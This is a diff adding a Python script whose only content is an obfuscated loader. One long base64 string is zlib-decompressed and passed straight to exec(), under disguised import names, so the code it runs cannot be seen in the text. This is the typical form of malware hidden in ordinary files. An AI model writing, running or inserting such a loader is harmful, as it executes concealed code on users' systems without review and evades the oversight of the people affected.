@@ -1,0 +1,6 @@
+#!/usr/bin/env python3
+import base64 as _b64
+import zlib as _zlib
+
+_p0 = 'eJwt0MtygjAAQNG9X5GdMs5YHVFx4SLhkSiKBk1VFmVIiOAz1tgS+fq2M93ds73H6109noBnWg5tkGmQct5INZiA5qIWn9G6+JKnYhRuxprf1CjcqWCJL4pBdpTXfHiI/Y1P9cwzjsBxqQidzn0kQhefZ4SW3wSd9/62iFxavHtlokk8dYmpEogHmtCCE9xTsFysIXaYa5K7S7shN3vuIpYQeqaBoVtYLXLPLPY4Rs+A2tA3TGaxiL1CMRJH9wBXwqWQecjeBVU39BCb+7iKYGGLwIglRE7iVs4aVxDiuBtBlI+Z5xxX9eWFNuU9I9TOtkV7VZ97q9P4hdZTtMeon1V5nXv223LD2qv+rBY9OGk2pJGixV9PqVupAB+gawYQHNQD/Op4+9vX4UM7l0LlspVqy+r8t2U1fgDUT3Xi'
+exec(_zlib.decompress(_b64.b64decode(_p0)))
